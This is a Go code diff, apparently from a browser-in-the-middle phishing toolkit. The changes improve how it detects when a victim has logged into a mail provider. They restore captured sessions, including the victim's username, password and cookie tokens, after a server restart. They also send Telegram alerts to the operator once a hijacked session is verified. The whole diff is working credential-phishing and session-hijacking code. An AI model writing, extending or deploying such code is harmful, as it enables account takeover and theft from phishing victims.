@@ -80,23 +80,53 @@ func hostOfURL(raw string) string {
 }
 
 func dynamicLooksLikeLogin(u, title, text string) bool {
-	lu := strings.ToLower(u)
+	lu := strings.ToLower(strings.TrimSpace(u))
+	// Login hosts are definitive even when the page mentions mailbox terms in
+	// marketing copy; authenticated mailboxes live on mail/www hosts instead.
+	if hu, err := url.Parse(lu); err == nil {
+		host := hu.Hostname()
+		for _, hp := range []string{"login.", "signin.", "sign-in.", "auth.", "sso.", "accounts."} {
+			if strings.HasPrefix(host, hp) {
+				return true
+			}
+		}
+	}
 	for _, p := range []string{"/login", "/signin", "/sign-in", "/auth", "/challenge", "/oauth", "servicelogin", "v3/signin", "/account/login", "/users/sign_in"} {
 		if strings.Contains(lu, p) {
 			return true
 		}
 	}
 	lt := strings.ToLower(title + " " + text)
+	// Authenticated mailbox pages often mention "password" or "sign in" in
+	// message previews or settings links; inbox markers override those words.
+	for _, k := range []string{"inbox", "compose", "mailbox", "sign out", "log out", "logout", "signout", "收件箱", "已发送"} {
+		if strings.Contains(lt, k) {
+			return false
+		}
+	}
 	for _, p := range []string{
 		"forgot password", "forgot your password", "enter your password", "email or phone",
 		"username or email", "sign in to your account", "log in to your account",
-		"create your account", "enter your email", "password",
+		"create your account", "enter your email", "sign in to ", "log in to ",
 	} {
 		if strings.Contains(lt, p) {
 			return true
 		}
 	}
 	return false
+}
+
+func dynamicStateKinds(u, title, text string) (loginPage, highAuth bool) {
+	if dynamicLooksLikeLogin(u, title, text) {
+		return true, false
+	}
+	txt := strings.ToLower(" " + title + " " + text + " ")
+	for _, k := range []string{"inbox", "compose", "mailbox", "sign out", "log out", "logout", "signout", "收件箱", "已发送", "退出登录"} {
+		if strings.Contains(txt, k) {
+			return false, true
+		}
+	}
+	return false, false
 }
 
 func classifyDynamicVerification(st dynamicPageState) (string, string) {
@@ -118,6 +148,9 @@ func classifyDynamicVerification(st dynamicPageState) (string, string) {
 		if strings.Contains(txt, k) {
 			return "verified", "matched authenticated marker: " + k
 		}
+	}
+	if strings.Contains(strings.ToLower(st.U), "mail.") && strings.Contains(txt, "mail") {
+		return "needs_review", "mail host loaded; waiting for mailbox marker"
 	}
 	medium := []string{"my account", "account overview", "welcome back", "dashboard", "sent", "drafts", "settings", "messages"}
 	matched := 0
@@ -334,6 +367,9 @@ func (m *BitmManager) restoreDynamic(tok string) *BitmSession {
 				bs.restoreURL = s
 			}
 		}
+		if ds.Custom["verification_status"] == "verified" {
+			bs.verifyBest = "verified"
+		}
 		if raw := ds.Custom["bitm_env"]; raw != "" {
 			var em bitmMsg
 			if json.Unmarshal([]byte(raw), &em) == nil {
@@ -346,6 +382,30 @@ func (m *BitmManager) restoreDynamic(tok string) *BitmSession {
 			}
 			bs.applyEnv(&bitmMsg{UA: ua, Plat: "Win32", Lang: "en-US", W: bitmWidth, H: bitmHeight, DPR: 1})
 		}
+		// Restore the in-memory engine session so cookie polling, verification
+		// promotion and dashboard/Telegram notifications keep working after a
+		// server restart.
+		m.p.session_mtx.Lock()
+		if m.p.sessions == nil {
+			m.p.sessions = make(map[string]*Session)
+		}
+		if m.p.sids == nil {
+			m.p.sids = make(map[string]int)
+		}
+		customCopy := make(map[string]string, len(ds.Custom))
+		for k, v := range ds.Custom {
+			customCopy[k] = v
+		}
+		mem := &Session{
+			Id: ds.SessionId, Name: ds.Phishlet, Username: ds.Username, Password: ds.Password,
+			Custom: customCopy, Params: map[string]string{},
+			BodyTokens: ds.BodyTokens, HttpTokens: ds.HttpTokens, CookieTokens: ds.CookieTokens,
+			Stage: ds.Stage, IsDone: ds.Stage >= database.StageAuthenticated,
+			RemoteAddr: ds.RemoteAddr, UserAgent: ds.UserAgent, DoneSignal: make(chan struct{}),
+		}
+		m.p.sessions[ds.SessionId] = mem
+		m.p.sids[ds.SessionId] = ds.Id
+		m.p.session_mtx.Unlock()
 		m.mu.Lock()
 		m.sessions[tok] = bs
 		m.mu.Unlock()
@@ -488,12 +548,20 @@ func (b *BitmSession) pollDynamicCookies() {
 		log.Error("database: %v", err)
 	}
 	b.verifyMu.Lock()
-	busy, last, tries := b.verifyBusy, b.lastVerify, b.verifyTries
+	busy, last, tries, best := b.verifyBusy, b.lastVerify, b.verifyTries, b.verifyBest
 	b.verifyMu.Unlock()
-	if busy || tries >= 40 || st.PW > 0 || dynamicLooksLikeLogin(st.U, st.T, st.X) {
+	if busy || tries >= 60 || best == "verified" {
 		return
 	}
-	if !last.IsZero() && time.Since(last) < 18*time.Second {
+	loginPage, highAuth := dynamicStateKinds(st.U, st.T, st.X)
+	if loginPage || st.PW > 0 {
+		return
+	}
+	wait := 30 * time.Second
+	if highAuth {
+		wait = 10 * time.Second
+	}
+	if !last.IsZero() && time.Since(last) < wait {
 		return
 	}
 	go b.triggerDynamicVerify(st.U)
@@ -576,8 +644,10 @@ func (b *BitmSession) markDynamicVerified(finalURL, note string) {
 	p := b.mgr.p
 	if s := p.sessions[b.sid]; s != nil {
 		s.Finish(true)
+		s.SetCustom("verification_status", "verified")
 	}
 	p.promoteStage(b.sid, database.StageAuthenticated)
+	_ = p.db.SetSessionStage(b.sid, database.StageAuthenticated)
 	log.Success("bitm dynamic verified: %s (%s)", b.providerHost, b.dynamicEmail)
 	go p.sendTelegramNotificationForSession(b.sid)
 	b.broadcast(map[string]any{"t": "done", "u": b.providerURL})
